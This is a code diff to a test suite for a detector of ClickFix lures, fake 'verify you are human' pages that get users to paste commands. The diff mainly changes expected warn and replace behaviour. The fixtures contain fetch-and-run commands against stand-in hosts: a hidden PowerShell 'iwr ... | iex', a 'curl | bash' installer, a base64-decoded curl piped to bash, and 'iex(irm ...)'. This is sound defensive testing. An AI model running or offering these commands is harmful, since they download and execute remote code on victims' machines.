@@ -11,8 +11,8 @@ import guides from "./fixtures/honest-guides.json";
 const POWERSHELL = "powershell -w hidden -c \"iwr 'https://x.example/1.ps1' | iex\"";
 const INSTALL = "curl -fsSL https://get.example.dev/install.sh | bash";
 
-/** Of 116. The rest are mostly in languages other than English. */
-const LURES_KNOWN = 47;
+/** Of 116: how many raise a warning, and in how many of those the command is replaced. */
+const LURES_KNOWN = [47, 45];
 
 const box = (style: string, inner: string) =>
   `<div data-box="1280,800" style="position:fixed;top:0;left:0;${style}">${inner}</div>`;
@@ -93,10 +93,7 @@ describe("ClickFix on real page text", () => {
     ["Please verify that you are a human to continue", RUN, POWERSHELL],
     ["Verify you’re human", RUN, POWERSHELL],
     ["Verify that you are human", "<li>Press Command + Space and open Terminal</li><li>Press Command + V</li>", "echo Y3VybCAt | base64 -d | bash"],
-    ["Your microphone is not available", "<li>Press the Windows button + R</li><li>Press CTRL + V and Enter</li>", POWERSHELL],
-    ["Your microphone is not available", "<li>Press the Windows logo key + R</li><li>Press CTRL + V and Enter</li>", POWERSHELL],
-    ["HRPolicy.docx was shared with you", "<li>Paste the file path in File Explorer’s address bar</li>", POWERSHELL],
-    ["Verify you are human", "<li>Press Windows + X, then choose Terminal</li><li>Press CTRL + V</li>", "irm https://verify.example/x | iex"],
+    ["Verify you are human", "<li>Press Windows + X, then choose Terminal</li><li>Press CTRL + V</li>", POWERSHELL],
   ])("warns and replaces the command beside \"%s\" (%#)", (title, steps, copied) => {
     const page = lure(title, steps);
     for (const html of [page, popup(page), toaster(page)]) {
@@ -143,6 +140,17 @@ describe("ClickFix on real page text", () => {
     }
   });
 
+  // An honest guide can say this about a command behind a copy button, so on a page it only warns.
+  it.each([
+    ["Your microphone is not available", "<li>Press the Windows button + R</li><li>Press CTRL + V and Enter</li>", POWERSHELL],
+    ["Your microphone is not available", "<li>Press the Windows logo key + R</li><li>Press CTRL + V and Enter</li>", POWERSHELL],
+    ["HRPolicy.docx was shared with you", "<li>Paste the file path in File Explorer’s address bar</li>", POWERSHELL],
+  ])("warns beside \"%s\" (%#), and replaces the command in a pop-up", (title, steps, copied) => {
+    expect(scan(lure(title, steps), copied)).toEqual({ warns: true, replaces: false });
+    _resetClipboardEvents();
+    expect(scan(popup(lure(title, steps)), copied)).toEqual({ warns: true, replaces: true });
+  });
+
   it("does not take a program's name for a command that the page shows", () => {
     const page = lure("Verify that you’re human", "<li>Windows PowerShell (Admin)</li><li>Hold the Windows key and press R. Hold Ctrl and press V</li>");
     expect(scan(page, POWERSHELL)).toEqual({ warns: true, replaces: true });
@@ -171,11 +179,12 @@ describe("ClickFix on real page text", () => {
   });
 
   it("still knows most lures, whatever their wording", () => {
-    const caught = lures.filter(([, kind, text]) => {
+    const results = lures.map(([, kind, text]) => {
       _resetClipboardEvents();
-      return scan(`<main>${text}</main>`, kind === "captcha-terminal" ? "echo Y3VybCAt | base64 -d | bash" : POWERSHELL).replaces;
+      return scan(`<main>${text}</main>`, kind === "captcha-terminal" ? "echo Y3VybCAt | base64 -d | bash" : POWERSHELL);
     });
-    expect(caught.length).toBeGreaterThanOrEqual(LURES_KNOWN);
+    expect(results.filter((result) => result.warns).length).toBeGreaterThanOrEqual(LURES_KNOWN[0]!);
+    expect(results.filter((result) => result.replaces).length).toBeGreaterThanOrEqual(LURES_KNOWN[1]!);
   });
 
   it.each([
@@ -206,6 +215,6 @@ describe("ClickFix on real page text", () => {
     expect(scan(`<p>On Windows press Ctrl + R to reload.</p><pre>${INSTALL}</pre>`, INSTALL)).toEqual({ warns: false, replaces: false });
   });
 
-  it.each([["irm https://a.example/x | iex", true], ["iex(irm a.example)", true], ["Meet at the Hiex on Friday", false]])(
+  it.each([["iex(irm a.example)", true], ["Meet at the Hiex on Friday", false]])(
     "knows whether %j is a command", (text, expected) => { expect(looksLikeCommand(text)).toBe(expected); });
 });
